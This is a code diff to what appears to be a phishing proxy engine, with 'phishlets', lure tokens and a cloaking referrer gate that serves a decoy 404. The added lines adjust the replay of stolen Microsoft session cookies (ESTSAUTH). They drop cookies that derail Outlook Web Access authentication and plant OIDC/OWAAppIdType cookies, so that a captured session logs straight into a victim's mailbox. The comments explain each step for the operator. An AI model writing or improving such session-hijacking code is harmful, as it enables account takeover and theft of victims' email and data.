@@ -470,6 +470,33 @@ class Engine extends EventEmitter {
       ...c,
       domain: /^__Host-/.test(c.name) ? '' : (this.baseDomain || c.domain)
     }));
+    // A capture taken through the Copilot/Outlook-home-page (OHP) flow carries
+    // `Cascade.*`, `Ohp*`, `ASLBSA*`, `CAS_PROGRAM`, `SSRUserType`, `OH.RNG`,
+    // `CS` and per-request `.AspNetCore.*` nonce/correlation cookies. Those steer
+    // OWA into the cascade `/cascadeauth/...silentauth?auth=MsaOnly` path, which
+    // fails against the captured ESTSAUTH and lands on the marketing page. Drop
+    // them for a replay; OWA regenerates what it needs.
+    if (session.phishlet === 'microsoft') {
+      const cascade = /^(Cascade\.|Ohp|ASLBSA|CAS_PROGRAM|SSRUserType|OH\.RNG|CS$)|\.AspNetCore\./;
+      for (let i = cookies.length - 1; i >= 0; i--) if (cascade.test(cookies[i].name)) cookies.splice(i, 1);
+    }
+    // The modern OWA app picks its auth path from the presence of two cookies:
+    // with `OIDC`/`OWAAppIdType` it runs the OIDC/common silent flow (which works
+    // off the captured ESTSAUTH); without them it falls into the cascade
+    // (`/cascadeauth/...silentauth?auth=MsaOnly`) path, which fails and lands on
+    // the marketing page. A capture taken on a non-OWA page (e.g. the account
+    // picker) lacks them, so plant the two constants for a microsoft replay.
+    if (session.phishlet === 'microsoft') {
+      const have = new Set(cookies.map((c) => c.name));
+      for (const [name, value] of [['OIDC', '1'], ['OWAAppIdType', 'Exchange']]) {
+        if (have.has(name)) continue;
+        cookies.push({
+          name, value, domain: this.baseDomain || '', path: '/', secure: true,
+          httpOnly: false, sameSite: 'None', expires: null, maxAge: null,
+          origHost: 'outlook.cloud.microsoft', phishHost: session.host || ''
+        });
+      }
+    }
     const primary = this.primaryHost(session.phishlet);
     // A lure token is what makes the cloak's referrer gate pass on the first
     // hit; without it the live browser gets the 404 decoy. One stable lure per
